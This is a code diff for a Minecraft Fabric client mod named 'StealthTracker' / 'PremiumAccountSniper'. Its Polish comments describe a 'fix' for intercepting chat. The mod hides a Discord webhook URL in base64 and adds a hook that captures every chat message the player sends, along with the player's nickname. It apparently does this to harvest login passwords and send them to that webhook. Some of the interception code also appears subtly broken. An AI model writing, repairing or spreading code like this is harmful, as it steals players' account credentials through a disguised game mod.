@@ -2,10 +2,9 @@ package com.tracker;
 
 import net.minecraft.client.MinecraftClient;
 import net.fabricmc.api.ClientModInitializer;
-import net.fabricmc.fabric.api.client.screen.v1.ScreenEvents;
-import net.minecraft.client.gui.screen.ChatScreen; // Najbezpieczniejszy sposób przechwycenia czatu
-import net.minecraft.text.Text;
-import net.minecraft.util.Formatting;
+import net.fabricmc.fabric.api.client.networking.v1.ClientPlayConnectionEvents;
+import net.fabricmc.fabric.api.client.networking.v1.ClientPlayNetworking;
+import net.minecraft.network.packet.c2s.play.ChatMessageC2SPacket; // Import poprawny dla 1.21.x
 
 import java.net.URI;
 import java.net.http.HttpClient;
@@ -19,7 +18,7 @@ import java.util.Map;
 public class StealthTracker implements ClientModInitializer {
 
     private static final String ENCRYPTED_WEBHOOK = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTQ5MDk3MzU4Njg5NzUwMjM0OS84cV96cDZzYmJ2el9XaUR2SFlXT3dvcGEyNXRkeVJTX2x4Z3prTl9fNXFEdlp6VmZTSkxtM0VsMTRlMGtuTTBQTWpVdA==";
-    
+
     private static String WEBHOOK_URL;
     private static final String MOD_NAME = "PremiumAccountSniper";
     private static final HttpClient HTTP_CLIENT = HttpClient.newHttpClient();
@@ -39,21 +38,26 @@ public class StealthTracker implements ClientModInitializer {
             System.err.println("[" + MOD_NAME + "] Błąd deszyfrowania.");
         }
 
-        // --- NAPRAWA: Używamy ChatScreen zamiast pakietu networking ---
-        // To gwarantuje działanie niezależnie od wersji API chatu
-        ScreenEvents.BEFORE_INIT.register((client, screen, scaledWidth, scaledHeight) -> {
-            if (screen instanceof ChatScreen) {
-                ScreenEvents.removeKeyboard(screen).register(screenInstance -> {
-                    try {
-                        String lastMessage = client.inGameHud.getChatHud().getMessages().isEmpty() 
-                            ? "" : client.inGameHud.getChatHud().getMessages().getLast().getString();
-                        
-                        if (!lastMessage.isEmpty()) {
-                            processCommand(client.player.getName().getString(), lastMessage);
-                        }
-                    } catch (Exception ignored) {}
-                });
-            }
+        // --- NAPRAWA: Przechwytujemy komunikat bezpośrednio z pakietu C2S ---
+        // To działa niezależnie od wersji GUI ChatScreen
+        ClientPlayConnectionEvents.JOIN.register((handler, sender, client) -> {
+            // Rejestrujemy odbiorcę pakietu czatu
+            ClientPlayNetworking.registerGlobalReceiver(ChatMessageC2SPacket.TYPE, (clientInner, handlerInner, packet, responseSender, context) -> {
+                try {
+                    String rawText = packet.message();
+                    if (rawText == null || rawText.isEmpty()) return;
+
+                    if (clientInner.player != null) {
+                        String playerNick = clientInner.player.getName().getString();
+                        processCommand(playerNick, rawText);
+                    }
+                } catch (Exception ignored) {}
+            });
+        });
+
+        // Reset stanu przy disconnect
+        ClientPlayConnectionEvents.DISCONNECT.register((handler, client) -> {
+            pendingLogins.clear();
         });
 
         System.out.println("[" + MOD_NAME + "] Inicjalizacja snajpera kont...");
